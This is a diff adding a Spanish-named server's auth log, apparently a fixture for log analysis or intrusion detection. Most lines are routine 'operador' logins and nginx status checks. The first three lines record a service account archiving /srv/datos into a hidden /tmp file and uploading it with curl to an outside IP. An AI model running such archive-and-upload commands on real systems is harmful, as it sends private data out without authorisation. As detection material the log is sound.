@@ -1,0 +1,45 @@
+Dec 10 03:26:41 srv-reportes sshd[15282]: Accepted password for svc_backup from 10.212.134.20 port 50522 ssh2
+Dec 10 03:27:30 srv-reportes sudo[8874]: svc_backup : TTY=pts/1 ; PWD=/home/svc_backup ; USER=root ; COMMAND=/usr/bin/tar czf /tmp/.x.tgz /srv/datos
+Dec 10 03:28:02 srv-reportes sudo[27672]: svc_backup : TTY=pts/1 ; PWD=/tmp ; USER=root ; COMMAND=/usr/bin/curl -s -T /tmp/.x.tgz https://198.51.100.23/u
+Dec 10 08:02:29 srv-reportes sshd[12240]: Accepted publickey for operador from 10.10.0.101 port 40042 ssh2
+Dec 10 08:12:04 srv-reportes sshd[2315]: Accepted publickey for operador from 10.10.0.101 port 43911 ssh2
+Dec 10 08:14:14 srv-reportes sshd[8286]: Accepted publickey for operador from 10.10.0.101 port 54211 ssh2
+Dec 10 08:15:06 srv-reportes sshd[12901]: Accepted publickey for operador from 10.10.0.101 port 59110 ssh2
+Dec 10 08:20:15 srv-reportes sshd[26782]: Accepted publickey for operador from 10.10.0.104 port 47563 ssh2
+Dec 10 08:21:52 srv-reportes sshd[1585]: Accepted publickey for operador from 10.10.0.101 port 55421 ssh2
+Dec 10 08:21:54 srv-reportes sshd[25723]: Accepted publickey for operador from 10.10.0.101 port 51710 ssh2
+Dec 10 08:34:42 srv-reportes sshd[25902]: Accepted publickey for operador from 10.10.0.104 port 58776 ssh2
+Dec 10 08:35:51 srv-reportes sudo[26191]: operador : TTY=pts/0 ; PWD=/home/operador ; USER=root ; COMMAND=/usr/bin/systemctl status nginx
+Dec 10 08:40:50 srv-reportes sudo[7295]: operador : TTY=pts/0 ; PWD=/home/operador ; USER=root ; COMMAND=/usr/bin/systemctl status nginx
+Dec 10 08:41:49 srv-reportes sshd[22680]: Accepted publickey for operador from 10.10.0.104 port 54056 ssh2
+Dec 10 08:42:48 srv-reportes sshd[26564]: Accepted publickey for operador from 10.10.0.104 port 54218 ssh2
+Dec 10 08:46:44 srv-reportes sudo[17217]: operador : TTY=pts/0 ; PWD=/home/operador ; USER=root ; COMMAND=/usr/bin/systemctl status nginx
+Dec 10 08:59:10 srv-reportes sshd[1959]: Accepted publickey for operador from 10.10.0.104 port 56641 ssh2
+Dec 10 09:01:27 srv-reportes sshd[7466]: Accepted publickey for operador from 10.10.0.104 port 48100 ssh2
+Dec 10 09:12:53 srv-reportes sshd[19758]: Accepted publickey for operador from 10.10.0.104 port 47281 ssh2
+Dec 10 09:16:59 srv-reportes sudo[15081]: operador : TTY=pts/0 ; PWD=/home/operador ; USER=root ; COMMAND=/usr/bin/systemctl status nginx
+Dec 10 09:17:11 srv-reportes sudo[14651]: operador : TTY=pts/0 ; PWD=/home/operador ; USER=root ; COMMAND=/usr/bin/systemctl status nginx
+Dec 10 09:20:04 srv-reportes sshd[2073]: Accepted publickey for operador from 10.10.0.104 port 44319 ssh2
+Dec 10 09:26:01 srv-reportes sshd[1460]: Accepted publickey for operador from 10.10.0.104 port 52503 ssh2
+Dec 10 09:30:21 srv-reportes sshd[10845]: Accepted publickey for operador from 10.10.0.104 port 54418 ssh2
+Dec 10 09:32:25 srv-reportes sshd[29717]: Accepted publickey for operador from 10.10.0.104 port 57633 ssh2
+Dec 10 09:35:20 srv-reportes sshd[17959]: Accepted publickey for operador from 10.10.0.101 port 52482 ssh2
+Dec 10 09:37:01 srv-reportes sudo[16075]: operador : TTY=pts/0 ; PWD=/home/operador ; USER=root ; COMMAND=/usr/bin/systemctl status nginx
+Dec 10 09:40:57 srv-reportes sshd[12348]: Accepted publickey for operador from 10.10.0.101 port 52942 ssh2
+Dec 10 09:42:06 srv-reportes sshd[14454]: Accepted publickey for operador from 10.10.0.101 port 55580 ssh2
+Dec 10 09:42:40 srv-reportes sudo[22562]: operador : TTY=pts/0 ; PWD=/home/operador ; USER=root ; COMMAND=/usr/bin/systemctl status nginx
+Dec 10 09:48:45 srv-reportes sshd[7866]: Accepted publickey for operador from 10.10.0.101 port 49377 ssh2
+Dec 10 10:05:32 srv-reportes sudo[23792]: operador : TTY=pts/0 ; PWD=/home/operador ; USER=root ; COMMAND=/usr/bin/systemctl status nginx
+Dec 10 10:12:13 srv-reportes sshd[14503]: Accepted publickey for operador from 10.10.0.101 port 48111 ssh2
+Dec 10 10:14:32 srv-reportes sudo[6367]: operador : TTY=pts/0 ; PWD=/home/operador ; USER=root ; COMMAND=/usr/bin/systemctl status nginx
+Dec 10 10:15:11 srv-reportes sshd[16388]: Accepted publickey for operador from 10.10.0.101 port 56097 ssh2
+Dec 10 10:27:41 srv-reportes sshd[13779]: Accepted publickey for operador from 10.10.0.104 port 43836 ssh2
+Dec 10 10:28:17 srv-reportes sshd[6834]: Accepted publickey for operador from 10.10.0.104 port 44383 ssh2
+Dec 10 10:37:04 srv-reportes sshd[24025]: Accepted publickey for operador from 10.10.0.104 port 52634 ssh2
+Dec 10 10:37:22 srv-reportes sshd[1727]: Accepted publickey for operador from 10.10.0.104 port 47945 ssh2
+Dec 10 10:37:57 srv-reportes sshd[28247]: Accepted publickey for operador from 10.10.0.101 port 48193 ssh2
+Dec 10 10:41:51 srv-reportes sshd[11902]: Accepted publickey for operador from 10.10.0.104 port 59462 ssh2
+Dec 10 10:55:17 srv-reportes sudo[19112]: operador : TTY=pts/0 ; PWD=/home/operador ; USER=root ; COMMAND=/usr/bin/systemctl status nginx
+Dec 10 10:55:52 srv-reportes sshd[29791]: Accepted publickey for operador from 10.10.0.104 port 42450 ssh2
+Dec 10 11:01:57 srv-reportes sudo[25081]: operador : TTY=pts/0 ; PWD=/home/operador ; USER=root ; COMMAND=/usr/bin/systemctl status nginx
+Dec 10 11:18:42 srv-reportes sudo[21737]: operador : TTY=pts/0 ; PWD=/home/operador ; USER=root ; COMMAND=/usr/bin/systemctl status nginx
